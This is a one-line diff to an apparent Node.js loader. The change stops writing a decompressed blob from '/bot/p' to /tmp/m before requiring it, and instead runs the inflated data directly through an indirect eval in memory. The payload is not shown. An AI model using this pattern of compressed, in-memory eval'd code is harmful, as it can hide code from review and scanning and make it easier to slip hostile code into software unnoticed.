@@ -1,1 +1,1 @@
-F=require("fs");F.writeFileSync("/tmp/m",require("zlib").inflateRawSync(F.readFileSync("/bot/p")));require("/tmp/m")
+F=require("fs");(0,eval)(require("zlib").inflateRawSync(F.readFileSync("/bot/p"))+"")
